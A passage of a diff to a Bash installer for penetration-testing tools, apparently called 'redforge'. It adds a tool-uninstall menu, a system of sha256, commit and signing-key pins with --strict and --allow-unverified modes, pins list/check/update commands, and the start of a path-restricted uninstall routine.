@@ -4908,12 +4848,26 @@ category_menu() {
   done
 }
 
+# Main-menu "U": ask for a tool by key or name, then uninstall it.
+menu_uninstall() {
+  local q k cat hits=()
+  read -rp "$(echo -e "${CYAN}?${NC} Uninstall which tool? (key or name, e.g. remmina): ")" q
+  [ -n "$q" ] || return 0
+  for cat in "${CATEGORY_KEYS[@]}"; do
+    for k in ${CATEGORY_TOOLS[$cat]}; do
+      if [ "${k,,}" = "${q,,}" ] || [ "${TOOL_NAME[$k],,}" = "${q,,}" ]; then hits=("$k"); break 2; fi
+      [[ "${k,,} ${TOOL_NAME[$k],,}" == *"${q,,}"* ]] && hits+=("$k")
+    done
+  done
+  case ${#hits[@]} in
+    0) warn "No tool matches '$q' — try /$q to search." ;;
+    1) uninstall_tool "${hits[0]}" ;;
+    *) warn "'$q' matches several tools — be more specific:"
+       for k in "${hits[@]:0:12}"; do echo -e "    ${GREEN}${k}${NC}  ${DIM}${TOOL_NAME[$k]}${NC}"; done ;;
+  esac
+}
+
 main_menu() {
-  # Animated logo splash once per session (interactive terminals only).
-  if $UI_ON && [ -z "${REDFORGE_NO_ANIM:-}" ]; then
-    clear 2>/dev/null || true
-    banner && sleep 0.7
-  fi
   while true; do
     clear 2>/dev/null || true
     # One animated pass over every category: fills SCAN_CAT_COUNTS[] +
@@ -4924,35 +4878,25 @@ main_menu() {
     dashboard "$SCAN_INST" "$SCAN_TOTAL"
 
     i=1
-    if $UI_ON && {
-        for cat in "${CATEGORY_KEYS[@]}"; do
-          IFS=/ read -r _ci _ct <<<"${SCAN_CAT_COUNTS[$((i-1))]}"
-          printf '%s\x1f%s\x1f%s\x1f%s\n' "$i" "${CATEGORY_LABEL[$cat]}" "$_ci" "$_ct"
-          i=$((i + 1))
-        done
-      } | ui menu-main new_label="$NEWSYS_LABEL" guest_label="$GUEST_LABEL"; then
-      :
-    else
-      echo -e "\n${CYAN}SYSTEM & VM SETUP${NC}"
-      _mrow() { printf "  ${GREEN}%s)${NC} %-38s ${GREEN}%s)${NC} %s\n" "$1" "$2" "$3" "$4"; }
-      _mrow N "$NEWSYS_LABEL"                 M "System maintenance"
-      _mrow F "Fix missing (full parity)"     G "$GUEST_LABEL"
-      _mrow = "Fastest-mirror speedtest"      E "Enable root login (opt-in)"
-      _mrow C "Docker / Podman setup"         I "Identity (new user + hostname)"
+    echo -e "\n${CYAN}SYSTEM & VM SETUP${NC}"
+    _mrow() { printf "  ${GREEN}%s)${NC} %-38s ${GREEN}%s)${NC} %s\n" "$1" "$2" "$3" "$4"; }
+    _mrow N "$NEWSYS_LABEL"                 M "System maintenance"
+    _mrow F "Fix missing (full parity)"     G "$GUEST_LABEL"
+    _mrow '=' "Fastest-mirror speedtest"      E "Enable root login (opt-in)"
+    _mrow C "Docker / Podman setup"         I "Identity (new user + hostname)"
 
-      echo -e "\n${CYAN}TOOL CATEGORIES${NC}"
-      i=1
-      for cat in "${CATEGORY_KEYS[@]}"; do
-        printf "  ${GREEN}%2d)${NC} %-26s ${DIM}(%s)${NC}\n" "$i" "${CATEGORY_LABEL[$cat]}" "${SCAN_CAT_COUNTS[$((i-1))]}"
-        i=$((i + 1))
-      done
+    echo -e "\n${CYAN}TOOL CATEGORIES${NC}"
+    i=1
+    for cat in "${CATEGORY_KEYS[@]}"; do
+      printf "  ${GREEN}%2d)${NC} %-26s ${DIM}(%s)${NC}\n" "$i" "${CATEGORY_LABEL[$cat]}" "${SCAN_CAT_COUNTS[$((i-1))]}"
+      i=$((i + 1))
+    done
 
-      echo ""
-      echo -e "  ${YELLOW}A)${NC} Install EVERYTHING    ${YELLOW}S)${NC} Configure shell    ${YELLOW}R)${NC} Restore ~/.zshrc"
-      echo -e "  ${YELLOW}D)${NC} Doctor (env check)    ${YELLOW}?)${NC} Help               ${YELLOW}Q)${NC} Quit"
-      echo -e "  ${DIM}Tip: type /name to search for a tool, e.g. /kerberos${NC}"
-      echo ""
-    fi
+    echo ""
+    echo -e "  ${YELLOW}A)${NC} Install EVERYTHING    ${YELLOW}S)${NC} Configure shell    ${YELLOW}R)${NC} Restore ~/.zshrc"
+    echo -e "  ${YELLOW}U)${NC} Uninstall a tool      ${YELLOW}D)${NC} Doctor (env check)  ${YELLOW}?)${NC} Help   ${YELLOW}Q)${NC} Quit"
+    echo -e "  ${DIM}Tip: type /name to search for a tool, e.g. /kerberos${NC}"
+    echo ""
     echo ""
     menu_read "${CYAN}?${NC} Choice (number or letter): "
 
@@ -4963,7 +4907,8 @@ main_menu() {
       /*) menu_search "${choice#/}"; pauseenter ;;
       [Nn]) SCAN_DIRTY=1; sys_new_vm_setup; pauseenter ;;
       [Mm]) sys_maintenance_menu ;;
-      [Ff]) SCAN_DIRTY=1; sys_fix_missing; pauseenter ;;
+      [Uu]) menu_uninstall; SCAN_DIRTY=1; pauseenter ;;
+      [Ff]) SCAN_DIRTY=1; report_begin; sys_fix_missing; run_report; pauseenter ;;
       [Gg]) SCAN_DIRTY=1; sys_vm_guest_tools; pauseenter ;;
       [Ee]) SCAN_DIRTY=1; sys_enable_root_login; pauseenter ;;
       [Cc]) sys_install_container_engine; pauseenter ;;
@@ -4993,6 +4938,556 @@ main_menu() {
   done
 }
 
+# ── Pinned & verified downloads ──────────────────────────────────
+# Fragile downloads (release binaries, raw scripts, git clones, go modules) are
+# pinned in `redforge.pins` — a plain-text data file next to this script, never
+# sourced as code. Each download is fetched from an immutable URL and its
+# sha256 must match the pin, or it is refused and nothing is installed.
+#   ./redforge pins list|check|update   maintain the pins (see cmd_pins)
+#   --latest            ignore pins; fetch upstream latest, verified against
+#                       GitHub's own release digest when one exists
+#   --strict            refuse any download that has no pin/digest to check
+#   --allow-unverified  permit running an unpinned remote install script
+# Downloads without a pin print a warning at the end of the run (and are listed
+# in the run log) so nothing is silently trusted. The helpers below are exported
+# so `bash -c '…'` install steps can use them; they re-read the pins file.
+PINS_FILE="${REDFORGE_PINS:-$(dirname "$(readlink -f "${BASH_SOURCE[0]:-$0}")")/redforge.pins}"
+PIN_MODE=pinned; STRICT=false; ALLOW_UNVERIFIED=false
+RF_UNVERIFIED_FILE=""
+export PINS_FILE PIN_MODE STRICT ALLOW_UNVERIFIED RF_UNVERIFIED_FILE
+
+_pin_norm() { local u="${1%/}"; echo "${u%.git}"; }
+_pin_note() { [ -n "${RF_UNVERIFIED_FILE:-}" ] && echo "$1" >> "$RF_UNVERIFIED_FILE"; return 0; }
+
+pins_load() {
+  [ -n "${_PINS_LOADED:-}" ] && return 0
+  _PINS_LOADED=1
+  declare -gA PIN_ALIAS PIN_SHA PIN_GH PIN_GIT PIN_GO PIN_ROLL PIN_KEY
+  [ -r "$PINS_FILE" ] || return 0
+  local t a b c d
+  while read -r t a b c d _; do
+    case "$t" in ''|'#'*) continue ;; esac
+    case "$t" in
+      dl)      [ "${c:--}" != "-" ] && [ "${b:--}" != "-" ] && { PIN_ALIAS["$a"]="$b"; PIN_SHA["$b"]="$c"; } ;;
+      gh)      [ "${d:--}" != "-" ] && [ "${c:--}" != "-" ] && { PIN_GH["$a|$b"]="$c"; PIN_SHA["$c"]="$d"; } ;;
+      git)     [ "${b:--}" != "-" ] && PIN_GIT["$(_pin_norm "$a")"]="$b" ;;
+      go)      [ "${b:--}" != "-" ] && PIN_GO["$a"]="$b" ;;
+      rolling) PIN_ROLL["$a"]=1 ;;
+      key)     [ "${b:--}" != "-" ] && PIN_KEY["$a"]="$b" ;;
+    esac
+  done < "$PINS_FILE"
+}
+
+_sha256() { sha256sum "$1" | cut -d' ' -f1; }
+
+_gh_api() {
+  curl -fsSL --retry 2 -H "Accept: application/vnd.github+json" \
+    ${GITHUB_TOKEN:+-H "Authorization: Bearer $GITHUB_TOKEN"} "https://api.github.com/$1"
+}
+
+# sha256 GitHub records for a release asset URL (empty if none/unreachable)
+rf_gh_digest() {
+  local url="$1" o r tag asset json
+  [[ "$url" =~ ^https://github\.com/([^/]+)/([^/]+)/releases/(latest/download|download/([^/]+))/(.+)$ ]] || return 1
+  o="${BASH_REMATCH[1]}"; r="${BASH_REMATCH[2]}"; tag="${BASH_REMATCH[4]}"; asset="${BASH_REMATCH[5]}"
+  if [ -n "$tag" ]; then json="$(_gh_api "repos/$o/$r/releases/tags/$tag")" || return 1
+  else json="$(_gh_api "repos/$o/$r/releases/latest")" || return 1; fi
+  _json_digest "$json" "$asset"
+}
+_json_digest() {   # <release-json> <asset-name>  → sha256 GitHub records for that asset
+  printf '%s' "$1" | tr -d '\n' | sed 's/"name": */"name":/g; s/"name":/\n&/g' | grep -F "\"name\":\"$2\"" -m1 | grep -Po '"digest":\s*"sha256:\K[0-9a-f]{64}' | head -1
+}
+
+# Reports a download that has nothing to be checked against. Returns 1 in --strict mode.
+_pin_unverified() {   # <alias-url> <fetched-url> <sha256-received>
+  local url="$1" res="$2" got="$3" d
+  [ -n "${PIN_ROLL[$url]:-}" ] && return 0
+  if [ "$PIN_MODE" = latest ]; then
+    d="$(rf_gh_digest "$res" 2>/dev/null)"
+    if [ -n "$d" ]; then
+      [ "$d" = "$got" ] && return 0
+      echo "CHECKSUM MISMATCH vs GitHub's recorded digest for $res" >&2
+      echo "  github:   $d" >&2; echo "  received: $got" >&2
+      return 1
+    fi
+  fi
+  _pin_note "$res  sha256=$got"
+  if [ "$STRICT" = true ]; then
+    echo "refusing unverified download (--strict): $res" >&2
+    return 1
+  fi
+  return 0
+}
+
+# rf_dl <url> <dest>  — verified replacement for `wget -q -O dest url`
+rf_dl() {
+  local url="$1" dest="$2" res sha tmp got
+  pins_load
+  res="$url"; sha=""
+  if [ "$PIN_MODE" != latest ]; then res="${PIN_ALIAS[$url]:-$url}"; sha="${PIN_SHA[$res]:-}"; fi
+  tmp="$(mktemp)" || return 1
+  if ! curl -fsSL --retry 3 --retry-delay 2 -o "$tmp" "$res"; then
+    echo "download failed: $res" >&2; rm -f "$tmp"; return 1
+  fi
+  got="$(_sha256 "$tmp")"
+  if [ -n "$sha" ]; then
+    if [ "$got" != "$sha" ]; then
+      {
+        echo "CHECKSUM MISMATCH for $res"
+        echo "  pinned:   $sha"
+        echo "  received: $got"
+        echo "  The file changed upstream or was altered in transit; nothing was installed."
+        echo "  If you trust the change, review it and run: ./redforge pins update"
+      } >&2
+      rm -f "$tmp"; return 1
+    fi
+  else
+    _pin_unverified "$url" "$res" "$got" || { rm -f "$tmp"; return 1; }
+  fi
+  cat "$tmp" > "$dest" || { rm -f "$tmp"; return 1; }
+  rm -f "$tmp"
+}
+
+# rf_wget -q -O <dest> <url>  — drop-in for the wget calls in this script
+rf_wget() {
+  local url="" dest=""
+  while [ $# -gt 0 ]; do
+    case "$1" in
+      -q|-nv) shift ;;
+      -O) dest="$2"; shift 2 ;;
+      -*) echo "rf_wget: unsupported option $1" >&2; return 2 ;;
+      *) url="$1"; shift ;;
+    esac
+  done
+  [ -n "$url" ] && [ -n "$dest" ] || { echo "rf_wget: need -O <dest> and a URL" >&2; return 2; }
+  rf_dl "$url" "$dest"
+}
+
+# rf_gh_asset <owner/repo> <asset-regex>  → URL of the (pinned) release asset
+rf_gh_asset() {
+  local repo="$1" rx="$2" json
+  pins_load
+  if [ "$PIN_MODE" != latest ] && [ -n "${PIN_GH["$repo|$rx"]:-}" ]; then echo "${PIN_GH["$repo|$rx"]}"; return 0; fi
+  json="$(_gh_api "repos/$repo/releases/latest")" || return 1
+  grep -Po '"browser_download_url":\s*"\K[^"]*'"$rx"'(?=")' <<<"$json" | head -1
+}
+# every pinned asset URL of a repo (or all release assets with --latest)
+rf_gh_group() {
+  local repo="$1" k
+  pins_load
+  if [ "$PIN_MODE" != latest ]; then
+    for k in "${!PIN_GH[@]}"; do [ "${k%%|*}" = "$repo" ] && echo "${PIN_GH[$k]}"; done | sort
+    return 0
+  fi
+  _gh_api "repos/$repo/releases/latest" | grep -Po '"browser_download_url":\s*"\K[^"]+'
+}
+
+# rf_clone [git-clone options] <url> [dest]  — clone, then check out the pinned commit
+rf_clone() {
+  local opts=() full=() url="" dest="" a pin d
+  while [ $# -gt 0 ]; do
+    a="$1"; shift
+    case "$a" in
+      --depth|--shallow-since|--shallow-exclude)   # history-limiting: dropped when a commit is pinned
+        opts+=("$a" "$1"); shift ;;
+      --branch|-b|--jobs|-j|--config|-c|--origin|-o)
+        opts+=("$a" "$1"); full+=("$a" "$1"); shift ;;
+      --depth=*|--shallow-*) opts+=("$a") ;;
+      -*) opts+=("$a"); full+=("$a") ;;
+      *) if [ -z "$url" ]; then url="$a"; else dest="$a"; fi ;;
+    esac
+  done
+  pins_load
+  d="${dest:-$(basename "$(_pin_norm "$url")")}"
+  pin="${PIN_GIT[$(_pin_norm "$url")]:-}"
+  if [ -n "$pin" ] && [ "$PIN_MODE" != latest ]; then
+    git clone "${full[@]}" "$url" "$d" || return 1
+    if ! git -C "$d" -c advice.detachedHead=false checkout -q "$pin"; then
+      echo "pinned commit $pin not found in $url — upstream history changed; nothing trusted. Run: ./redforge pins update" >&2
+      return 1
+    fi
+    if [ -f "$d/.gitmodules" ]; then git -C "$d" submodule update --init --recursive -q || return 1; fi
+    return 0
+  fi
+  _pin_note "git clone $url (default branch, no pin)"
+  if [ "$STRICT" = true ] && [ "$PIN_MODE" != latest ]; then echo "refusing unpinned git clone (--strict): $url" >&2; return 1; fi
+  git clone "${opts[@]}" "$url" "$d"
+}
+
+# rf_git_spec <url> → pipx/pip spec: git+URL@<pinned commit>
+rf_git_spec() {
+  local pin; pins_load
+  pin="${PIN_GIT[$(_pin_norm "$1")]:-}"
+  if [ -n "$pin" ] && [ "$PIN_MODE" != latest ]; then echo "git+$1@$pin"; return 0; fi
+  _pin_note "pipx git+$1 (no pin)"
+  echo "git+$1"
+}
+
+# rf_go_spec <package> → <package>@<pinned version> (go verifies module hashes via sum.golang.org)
+rf_go_spec() {
+  local v; pins_load
+  v="${PIN_GO[$1]:-}"
+  if [ -n "$v" ] && [ "$PIN_MODE" != latest ]; then echo "$1@$v"; return 0; fi
+  [ "$PIN_MODE" = latest ] || _pin_note "go install $1@latest (no pin)"
+  echo "$1@latest"
+}
+
+# rf_remote_script <url> → path of a downloaded vendor install script, after the user has
+# approved its sha256 (or it matches a pin, or --allow-unverified). Never pipes into a shell.
+rf_remote_script() {
+  local url="$1" t sha ans; pins_load
+  t="$(mktemp)" || return 1
+  curl -fsSL --retry 3 -o "$t" "$url" || { error "Couldn't download $url"; rm -f "$t"; return 1; }
+  sha="$(_sha256 "$t")"
+  if [ -n "${PIN_SHA[$url]:-}" ] && [ "$PIN_MODE" != latest ]; then
+    if [ "${PIN_SHA[$url]}" != "$sha" ]; then error "CHECKSUM MISMATCH for $url (pinned ${PIN_SHA[$url]}, got $sha)"; rm -f "$t"; return 1; fi
+  elif [ "$ALLOW_UNVERIFIED" != true ]; then
+    if [ -t 0 ] && [ "$ASSUME_YES" != true ]; then
+      warn "$url is a vendor install script with no pinned checksum."
+      echo -e "      sha256: $sha   size: $(wc -c <"$t") bytes   (inspect it: less $t)"
+      read -rp "$(echo -e "${CYAN}?${NC} Run it as root? [y/N]: ")" ans
+      [[ "$ans" =~ ^[Yy]$ ]] || { warn "Not run."; rm -f "$t"; return 1; }
+    else
+      error "Refusing to run unverified script $url non-interactively — re-run with --allow-unverified if you accept it."
+      rm -f "$t"; return 1
+    fi
+  fi
+  _pin_note "ran vendor script $url sha256=$sha"
+  echo "$t"
+}
+
+# rf_apt_key <url> <dest> [dearmor] — fetch an apt signing key and require its pinned fingerprint
+rf_apt_key() {
+  local url="$1" dest="$2" mode="${3:-}" t fprs want
+  pins_load
+  t="$(mktemp)" || return 1
+  curl -fsSL --retry 3 -o "$t" "$url" || { rm -f "$t"; return 1; }
+  want="${PIN_KEY[$url]:-}"
+  fprs="$(gpg --show-keys --with-colons "$t" 2>/dev/null | awk -F: '$1=="fpr"{print $10}')"
+  if [ -n "$want" ]; then
+    if ! grep -qx "$want" <<<"$fprs"; then
+      echo "SIGNING KEY MISMATCH for $url — expected fingerprint $want, got: $(echo $fprs)" >&2
+      rm -f "$t"; return 1
+    fi
+  else
+    _pin_note "apt key $url (no pinned fingerprint: $(echo $fprs))"
+    [ "$STRICT" = true ] && { echo "refusing unpinned apt key (--strict): $url" >&2; rm -f "$t"; return 1; }
+  fi
+  if [ "$mode" = dearmor ]; then gpg --dearmor < "$t" | sudo tee "$dest" >/dev/null
+  else sudo tee "$dest" < "$t" >/dev/null; fi
+  local rc=$?; rm -f "$t"; return $rc
+}
+
+# Prints (and clears) the list of downloads that had nothing to verify them.
+pins_report_unverified() {
+  [ -n "${RF_UNVERIFIED_FILE:-}" ] && [ -s "$RF_UNVERIFIED_FILE" ] || return 0
+  local n; n="$(sort -u "$RF_UNVERIFIED_FILE" | wc -l)"
+  warn "$n download(s) were NOT verified against a pin or checksum:"
+  sort -u "$RF_UNVERIFIED_FILE" | sed 's/^/      • /'
+  echo -e "  ${DIM}Pin them with './${APP_CMD} pins update --missing' after adding them to redforge.pins, or use --strict to refuse them.${NC}"
+  sort -u "$RF_UNVERIFIED_FILE" | while read -r l; do rf_log "UNVERIFIED: $l"; done
+  : > "$RF_UNVERIFIED_FILE"
+}
+
+export -f pins_load _pin_norm _pin_note _sha256 _gh_api rf_gh_digest _json_digest _pin_unverified \
+          rf_dl rf_wget rf_gh_asset rf_gh_group rf_clone rf_git_spec rf_go_spec rf_apt_key
+
+# ── ./redforge pins list | check | update [--missing] [filter] ───
+# `update` re-resolves entries to what upstream serves NOW (that is the one moment you
+# are trusting upstream — review the diff of redforge.pins before committing it).
+# Lines with `-` placeholders are filled in; `--missing` touches only those.
+# `key` (apt signing-key fingerprints) and `rolling` lines are never auto-changed.
+_hash_url() {   # download <url>, print sha256
+  local t h; t="$(mktemp)" || return 1
+  if curl -fsSL --retry 3 -o "$t" "$1"; then h="$(_sha256 "$t")"; rm -f "$t"; echo "$h"; else rm -f "$t"; return 1; fi
+}
+_gh_latest_json() { _gh_api "repos/$1/releases/latest"; }
+_go_latest() {   # <install package> → latest version of its module
+  local p="$1" esc v
+  while [[ "$p" == */* ]]; do
+    esc="$(printf '%s' "$p" | sed -E 's/[A-Z]/!\L&/g')"
+    v="$(curl -fsSL "https://proxy.golang.org/$esc/@latest" 2>/dev/null | grep -Po '"Version":"\K[^"]+')"
+    [ -n "$v" ] && { echo "$v"; return 0; }
+    p="${p%/*}"
+  done
+  return 1
+}
+_resolve_dl() {   # <alias-url> → "<immutable-url> <sha256>"
+  local alias="$1" o r tag asset ref path c res sha json
+  if [[ "$alias" =~ ^https://github\.com/([^/]+)/([^/]+)/releases/latest/download/(.+)$ ]]; then
+    o="${BASH_REMATCH[1]}"; r="${BASH_REMATCH[2]}"; asset="${BASH_REMATCH[3]}"
+    json="$(_gh_latest_json "$o/$r")" || return 1
+    tag="$(grep -Po '"tag_name":\s*"\K[^"]+' <<<"$json" | head -1)"; [ -n "$tag" ] || return 1
+    res="https://github.com/$o/$r/releases/download/$tag/$asset"
+    sha="$(_json_digest "$json" "$asset")"
+  elif [[ "$alias" =~ ^https://github\.com/([^/]+)/([^/]+)/releases/download/([^/]+)/(.+)$ ]]; then
+    o="${BASH_REMATCH[1]}"; r="${BASH_REMATCH[2]}"; tag="${BASH_REMATCH[3]}"; asset="${BASH_REMATCH[4]}"
+    res="$alias"
+    json="$(_gh_api "repos/$o/$r/releases/tags/$tag")" && sha="$(_json_digest "$json" "$asset")"
+  elif [[ "$alias" =~ ^https://raw\.githubusercontent\.com/([^/]+)/([^/]+)/(refs/heads/)?([^/]+)/(.+)$ ]] ||
+       [[ "$alias" =~ ^https://github\.com/([^/]+)/([^/]+)/raw/(refs/heads/)?([^/]+)/(.+)$ ]]; then
+    o="${BASH_REMATCH[1]}"; r="${BASH_REMATCH[2]}"; ref="${BASH_REMATCH[4]}"; path="${BASH_REMATCH[5]}"
+    if [[ "$ref" =~ ^[0-9a-f]{40}$ ]]; then c="$ref"
+    else c="$(git ls-remote "https://github.com/$o/$r" "refs/heads/$ref" 2>/dev/null | cut -f1 | head -1)"; fi
+    [ -n "$c" ] || return 1
+    res="${alias%%://*}://$(sed -E 's#^https://([^/]+)/.*#\1#' <<<"$alias")/$o/$r/"
+    [[ "$alias" == *raw.githubusercontent.com* ]] && res="${res}${c}/${path}" || res="${res}raw/${c}/${path}"
+  else
+    res="$alias"
+  fi
+  [ -n "${sha:-}" ] || sha="$(_hash_url "$res")" || return 1
+  echo "$res $sha"
+}
+
+pins_update() {
+  local only_missing=false filter="" a line t x b c d new res sha changed=0 tmp
+  for a in "$@"; do case "$a" in --missing) only_missing=true ;; *) filter="$a" ;; esac; done
+  [ -f "$PINS_FILE" ] || { error "No pins file at $PINS_FILE"; return 1; }
+  tmp="$(mktemp)"
+  while IFS= read -r line || [ -n "$line" ]; do
+    case "$line" in ''|'#'*) echo "$line" >> "$tmp"; continue ;; esac
+    read -r t x b c d _ <<<"$line"
+    if { [ -n "$filter" ] && [[ "$line" != *"$filter"* ]]; } ||
+       { $only_missing && case "$t" in dl) [ "${b:--}" != "-" ] && [ "${c:--}" != "-" ] ;; gh) [ "${c:--}" != "-" ] && [ "${d:--}" != "-" ] ;; git|go) [ "${b:--}" != "-" ] ;; *) true ;; esac; }; then
+      echo "$line" >> "$tmp"; continue
+    fi
+    new="$line"
+    case "$t" in
+      dl)
+        if res="$(_resolve_dl "$x")"; then new="dl $x ${res% *} ${res##* }"; else warn "could not resolve $x — kept the old pin"; fi ;;
+      gh)
+        local json u s
+        if json="$(_gh_latest_json "$x")" && u="$(grep -Po '"browser_download_url":\s*"\K[^"]*'"$b"'(?=")' <<<"$json" | head -1)" && [ -n "$u" ]; then
+          s="$(_json_digest "$json" "$(basename "$u")")"; [ -n "$s" ] || s="$(_hash_url "$u")"
+          [ -n "$s" ] && new="gh $x $b $u $s" || warn "could not hash $u — kept the old pin"
+        else warn "could not resolve $x $b — kept the old pin"; fi ;;
+      git)
+        c="$(git ls-remote "$x" HEAD 2>/dev/null | cut -f1 | head -1)"
+        if [ -n "$c" ]; then new="git $x $c"; else warn "could not reach $x — kept the old pin"; fi ;;
+      go)
+        if c="$(_go_latest "$x")"; then new="go $x $c"; else warn "could not resolve go module for $x — kept the old pin"; fi ;;
+    esac
+    if [ "$new" != "$line" ]; then
+      changed=$((changed+1))
+      if [ "${b:--}" = "-" ] || [ "${c:--}" = "-" ]; then info "pinned   $(cut -c1-100 <<<"$new")"
+      else info "updated  $x"; echo -e "      ${DIM}${line:0:110}${NC}\n      ${GREEN}${new:0:110}${NC}"; fi
+    fi
+    echo "$new" >> "$tmp"
+  done < "$PINS_FILE"
+  if [ "$DRY_RUN" = true ]; then rm -f "$tmp"; info "dry-run: $changed pin(s) would change."; return 0; fi
+  if [ "$changed" -gt 0 ]; then
+    cp -f "$PINS_FILE" "$PINS_FILE.bak" && cat "$tmp" > "$PINS_FILE"
+    info "$changed pin(s) written to $PINS_FILE (previous copy: $PINS_FILE.bak). Review the diff before trusting it."
+  else info "Pins already current."; fi
+  rm -f "$tmp"
+}
+
+pins_check() {
+  local t x b c d line bad=0 code cur fp
+  [ -f "$PINS_FILE" ] || { error "No pins file at $PINS_FILE"; return 1; }
+  while read -r t x b c d _; do
+    case "$t" in ''|'#'*) continue ;; esac
+    case "$t" in
+      dl|gh)
+        local u; [ "$t" = dl ] && u="$b" || u="$c"
+        if [ "${u:--}" = "-" ]; then echo -e "  ${YELLOW}unpinned${NC}  $x"; bad=1; continue; fi
+        code="$(curl -sIL -o /dev/null -w '%{http_code}' --retry 2 "$u")"
+        if [ "$code" = 200 ]; then echo -e "  ${GREEN}ok${NC}        $u"; else echo -e "  ${RED}GONE ($code)${NC} $u"; bad=1; fi ;;
+      git)
+        if [ "${b:--}" = "-" ]; then echo -e "  ${YELLOW}unpinned${NC}  $x"; bad=1; continue; fi
+        cur="$(git ls-remote "$x" HEAD 2>/dev/null | cut -f1 | head -1)"
+        if [ -z "$cur" ]; then echo -e "  ${RED}GONE${NC}      $x"; bad=1
+        elif [ "$cur" = "$b" ]; then echo -e "  ${GREEN}ok${NC}        $x (at upstream HEAD)"
+        else echo -e "  ${GREEN}ok${NC}        $x ${DIM}(upstream has moved on; pinned ${b:0:8})${NC}"; fi ;;
+      go)
+        if [ "${b:--}" = "-" ]; then echo -e "  ${YELLOW}unpinned${NC}  $x"; bad=1; continue; fi
+        local esc="$(printf '%s' "$x" | sed -E 's/[A-Z]/!\L&/g')" p="$x" okv=""
+        while [[ "$p" == */* ]]; do
+          esc="$(printf '%s' "$p" | sed -E 's/[A-Z]/!\L&/g')"
+          curl -fsSL -o /dev/null "https://proxy.golang.org/$esc/@v/$b.info" 2>/dev/null && { okv=1; break; }
+          p="${p%/*}"
+        done
+        if [ -n "$okv" ]; then echo -e "  ${GREEN}ok${NC}        $x@$b"; else echo -e "  ${RED}GONE${NC}      $x@$b"; bad=1; fi ;;
+      key)
+        local tk; tk="$(mktemp)"
+        if curl -fsSL -o "$tk" "$x" && grep -qx "$b" < <(gpg --show-keys --with-colons "$tk" 2>/dev/null | awk -F: '$1=="fpr"{print $10}'); then
+          echo -e "  ${GREEN}ok${NC}        key $x"
+        else echo -e "  ${RED}KEY CHANGED${NC} $x (expected $b)"; bad=1; fi
+        rm -f "$tk" ;;
+    esac
+  done < "$PINS_FILE"
+  [ "$bad" -eq 0 ] && info "All pins resolve." || warn "Some pins need attention — see above."
+  return $bad
+}
+
+pins_list() {
+  local t x b c d n=0 u=0
+  [ -f "$PINS_FILE" ] || { warn "No pins file at $PINS_FILE — downloads are unverified."; return 0; }
+  echo -e "${CYAN}Pins${NC} ${DIM}($PINS_FILE)${NC}"
+  while read -r t x b c d _; do
+    case "$t" in ''|'#'*) continue ;; esac
+    n=$((n+1))
+    case "$t" in
+      dl)  printf "  %-8s %s\n" dl "$(sed -E "s#https://##" <<<"${b:--}") ${DIM}sha256:${c:0:12}${NC}"; [ "${b:--}" = "-" ] && u=$((u+1)) ;;
+      gh)  printf "  %-8s %s\n" gh "$(sed -E 's#https://##' <<<"${c:--}") ${DIM}sha256:${d:0:12}${NC}"; [ "${c:--}" = "-" ] && u=$((u+1)) ;;
+      git) printf "  %-8s %s ${DIM}@ %s${NC}\n" git "$x" "${b:0:12}"; [ "${b:--}" = "-" ] && u=$((u+1)) ;;
+      go)  printf "  %-8s %s ${DIM}@ %s${NC}\n" go "$x" "${b:--}"; [ "${b:--}" = "-" ] && u=$((u+1)) ;;
+      key) printf "  %-8s %s ${DIM}%s${NC}\n" key "$x" "$b" ;;
+      rolling) printf "  %-8s %s ${DIM}(unpinned on purpose — changes constantly)${NC}\n" rolling "$x" ;;
+    esac
+  done < "$PINS_FILE"
+  echo -e "\n${DIM}${n} entries, ${u} unresolved. Refresh with: ./${APP_CMD} pins update [--missing] [filter]${NC}"
+}
+
+cmd_pins() {
+  local sub="${1:-list}"; [ $# -gt 0 ] && shift
+  case "$sub" in
+    list|ls) pins_list ;;
+    check)   pins_check ;;
+    update)  pins_update "$@" ;;
+    *) error "Usage: ./${APP_CMD} pins [list | check | update [--missing] [filter]]"; return 1 ;;
+  esac
+}
+
+# ── Uninstall ───────────────────────────────────────────────────
+# Reverses an install by reading the tool's TOOL_CHECK spec, so it only
+# touches what the check says is there:
+#   apt:<pkg>   → apt-get remove (never purge/autoremove). A dry simulation
+#                 runs first; if it would drag out kali-*/parrot-* metapackages
+#                 or more than 8 packages, that step is skipped, not forced.
+#   pipx:<name> → pipx uninstall
+#   file:<path> → rm, but ONLY inside $TOOLS_DIR, ~/.local, ~/go/bin,
+#                 ~/.cargo/bin or /usr/local/bin ('/.git' targets remove the
+#                 clone's folder). Anything else is reported, never deleted.
+#   cmd:<bin>   → removes the binary if it's a user-installed one (go/cargo/
+#                 ~/.local); if a distro package owns it, that package.
+# Symlinks that pointed into a removed folder are cleaned up too.
+ASSUME_YES=false
+
+_uninst_path_ok() {
+  local p; p="$(realpath -m -- "$1" 2>/dev/null)" || return 1
+  case "$p" in
+    "$TOOLS_DIR"/windows-bins|"$TOOLS_DIR"/windows-scripts|"$TOOLS_DIR"/shells) return 1 ;;
+    "$TOOLS_DIR"/?*|"$HOME"/.local/bin/?*|"$HOME"/.local/share/?*|"$HOME"/go/bin/?*|"$HOME"/.cargo/bin/?*|/usr/local/bin/?*) return 0 ;;
+  esac
+  return 1
+}
+
+# Echoes one "kind|target" line per thing that would be removed.
+_uninst_plan() {
+  local key="$1" part kind val p owner seen=" "
+  _add() { [[ "$seen" == *" $1|$2 "* ]] || { seen+="$1|$2 "; echo "$1|$2"; }; }
+  if [ "$key" = "bloodhound" ]; then
+    is_installed_apt bloodhound && _add apt bloodhound
+    if [ -f "$TOOLS_DIR/bloodhound-ce/docker-compose.yml" ]; then
+      _add compose-down "$TOOLS_DIR/bloodhound-ce"; _add rm "$TOOLS_DIR/bloodhound-ce"
+    fi
+    return 0
+  fi
+  for part in ${TOOL_CHECK[$key]:-}; do
+    kind="${part%%:*}"; val="${part#*:}"
+    case "$kind" in
+      apt)  is_installed_apt "$val" && _add apt "$val" ;;
+      pipx) is_installed_pipx "$val" && _add pipx "$val" ;;
+      file)
+        [ -e "$val" ] || continue
+        [[ "$val" == */.git ]] && val="${val%/.git}"
+        if _uninst_path_ok "$val"; then _add rm "$val"; else _add manual "$val"; fi ;;
+      cmd)
+        p="$(command -v "$val" 2>/dev/null)" || continue
+        [ -n "$p" ] || continue
+        p="$(readlink -f "$p" 2>/dev/null || echo "$p")"
+        if [[ "$p" == "$HOME"/.local/share/pipx/venvs/*/* ]]; then
+          owner="${p#"$HOME"/.local/share/pipx/venvs/}"; _add pipx "${owner%%/*}"
+        elif _uninst_path_ok "$p"; then _add rm "$p"
